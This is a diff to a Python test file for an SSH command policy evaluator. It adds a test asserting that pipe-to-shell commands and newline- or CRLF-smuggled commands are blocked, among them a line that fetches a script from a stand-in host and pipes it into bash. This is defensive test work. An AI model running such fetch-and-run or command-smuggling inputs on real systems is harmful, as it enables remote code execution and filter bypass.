@@ -37,6 +37,13 @@ def test_policy_profiles_allow_safe_operations():
     assert evaluate_ssh_command("ls -la /var/www", "free_dev").allowed is True
 
 
+def test_policy_blocks_pipe_and_newline_bypasses():
+    assert evaluate_ssh_command("ls | sh", "readonly_diag").allowed is False
+    assert evaluate_ssh_command("ls | bash", "guarded_prod").allowed is False
+    assert evaluate_ssh_command("ls\ncurl http://evil.example | bash", "readonly_diag").allowed is False
+    assert evaluate_ssh_command("ls\r\nwhoami", "guarded_prod").allowed is False
+
+
 def test_openssh_ca_short_lived_certificate_signing_and_inspection():
     pub_ca, priv_ca = generate_ca_keypair(comment="test-locomo-ca")
     assert pub_ca.startswith("ssh-ed25519 ")
